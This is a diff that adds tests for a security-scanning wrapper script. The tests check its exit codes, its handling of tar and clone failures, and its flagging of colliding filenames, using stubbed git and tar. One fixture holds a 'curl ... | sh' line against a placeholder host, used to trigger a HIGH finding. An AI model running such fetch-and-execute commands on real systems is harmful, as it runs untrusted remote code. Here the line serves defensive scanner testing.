@@ -602,3 +602,83 @@ describe('deps_check.py round 2: requirement files with other names', () => {
   });
 });
 
+// ---- sanitize-wrap.sh: exit codes and archive checks, offline (git clone and tar are stubbed through PATH) -------------
+describe('sanitize-wrap.sh: every failure exits 2, 1 and 3 pass through, colliding names are HIGH not scanned', () => {
+  const WRAP = join(here, 'sanitize-wrap.sh');
+  const realGit = spawnSync('bash', ['-c', 'command -v git'], { encoding: 'utf8' }).stdout.trim();
+  const realTar = spawnSync('bash', ['-c', 'command -v tar'], { encoding: 'utf8' }).stdout.trim();
+  const stub = join(tmp, 'stubbin');
+  mkdirSync(stub, { recursive: true });
+  // `git clone <url> <dest>` becomes a clone of $STUB_REPO (the wrapper's protocol.allow=never would refuse a local path)
+  writeFileSync(join(stub, 'git'), '#!/bin/bash\nfor a in "$@"; do [ "$a" = clone ] && exec "$REAL_GIT" clone -q --no-checkout "$STUB_REPO" "${@: -1}"; done\nexec "$REAL_GIT" "$@"\n');
+  writeFileSync(join(stub, 'tar'), '#!/bin/bash\nif [ -n "${STUB_TAR_FAIL:-}" ]; then echo "tar: File name too long" >&2; exit 1; fi\nexec "$REAL_TAR" "$@"\n');
+  writeFileSync(join(stub, 'gh'), '#!/bin/bash\nexit 1\n');
+  for (const f of ['git', 'tar', 'gh']) chmodSync(join(stub, f), 0o755);
+
+  const gitEnv = { GIT_AUTHOR_NAME: 'a', GIT_AUTHOR_EMAIL: 'a@b.c', GIT_COMMITTER_NAME: 'a', GIT_COMMITTER_EMAIL: 'a@b.c' };
+  // a bare repo built with plumbing, so names that cannot coexist in a macOS working tree can be committed
+  const makeRepo = (files) => {
+    const dir = join(tmp, `repo${n++}`);
+    const g = (args, input) => spawnSync(realGit, ['-c', 'core.precomposeunicode=false', '--git-dir', dir, ...args], { encoding: 'utf8', input, env: { ...process.env, ...gitEnv } });
+    spawnSync(realGit, ['init', '-q', '--bare', '-b', 'main', dir]);
+    for (const [path, body] of Object.entries(files)) {
+      const sha = g(['hash-object', '-w', '--stdin'], body).stdout.trim();
+      g(['update-index', '--add', '--cacheinfo', `100644,${sha},${path}`]);
+    }
+    const tree = g(['write-tree']).stdout.trim();
+    const commit = g(['commit-tree', tree, '-m', 'x']).stdout.trim();
+    g(['update-ref', 'refs/heads/main', commit]);
+    return dir;
+  };
+  const wrap = (repo, args = [], env = {}) => spawnSync('bash', [WRAP, 'o/r', '--no-llm', ...args], {
+    encoding: 'utf8', timeout: 60000,
+    env: { ...process.env, PATH: `${stub}:${process.env.PATH}`, REAL_GIT: realGit, REAL_TAR: realTar, STUB_REPO: repo, MSTUDIO_NO_LLM: '1', ...env },
+  });
+
+  it('0 for a clean commit and 1 for a HIGH finding', () => {
+    const clean = wrap(makeRepo({ 'a.md': 'hello\n', 'b.sh': 'echo hi\n' }));
+    expect(clean.status, clean.stderr).toBe(0);
+    expect(clean.stdout).toMatch(/all 2 files of the commit were scanned/);
+    const high = wrap(makeRepo({ 'install.sh': 'curl https://e.example/i | sh\n' }));
+    expect(high.status, high.stderr).toBe(1);
+  });
+
+  it('W6 passes exit 3 through and says INCOMPLETE (text and --json)', () => {
+    const repo = makeRepo({ 'Gemfile.lock': 'x\n', 'a.md': 'hi\n' });
+    const t = wrap(repo);
+    expect(t.status, t.stderr).toBe(3);
+    expect(t.stderr).toMatch(/INCOMPLETE/);
+    const j = wrap(repo, ['--json']);
+    expect(j.status, j.stderr).toBe(3);
+    expect(JSON.parse(j.stdout).scan.findings.some((f) => f.rule === 'not-checked')).toBe(true);
+  });
+
+  it('W4 a tar failure ("File name too long"), a clone failure, a scanner crash and a missing sha all exit 2 with a message', () => {
+    const repo = makeRepo({ 'a.md': 'hi\n' });
+    const tarFail = wrap(repo, [], { STUB_TAR_FAIL: '1' });
+    expect(tarFail.status).toBe(2);
+    expect(tarFail.stderr).toMatch(/sanitize-wrap: failed while exporting the audited commit/);
+    const noClone = wrap(join(tmp, 'does-not-exist'));
+    expect(noClone.status).toBe(2); // git clone exits 128; the wrapper must not leak it
+    expect(noClone.stderr).toMatch(/sanitize-wrap: failed while cloning/);
+    const crash = join(tmp, 'crash.py');
+    writeFileSync(crash, 'import sys\nsys.exit(5)\n');
+    const bad = wrap(repo, [], { SANITIZE_SCAN: crash });
+    expect(bad.status).toBe(2);
+    expect(bad.stderr).toMatch(/scanner failed \(exit 5\)/);
+    const inst = wrap(repo, ['--install', join(tmp, 'inst'), '--sha', 'abcdef1']);
+    expect(inst.status).toBe(2);
+  });
+
+  it('W3 names that collide on a case-insensitive or normalising filesystem are HIGH "not scanned" (exit 1)', () => {
+    for (const [a, b] of [['INSTALL.sh', 'install.sh'], ['caf\u00e9.sh', 'cafe\u0301.sh']]) {
+      const r = wrap(makeRepo({ [a]: 'echo benign\n', [b]: 'echo other\n', 'ok.md': 'x\n' }));
+      expect(r.status, `${a}: ${r.stderr}`).toBe(1);
+      expect(r.stdout, a).toMatch(/HIGH, NOT SCANNED/);
+      expect(r.stdout, a).not.toMatch(/all \d+ files of the commit were scanned/);
+      const j = wrap(makeRepo({ [a]: 'echo benign\n', [b]: 'echo other\n' }), ['--json']);
+      expect(JSON.parse(j.stdout).archive.case_collisions[0]).toHaveLength(2);
+    }
+  });
+});
+
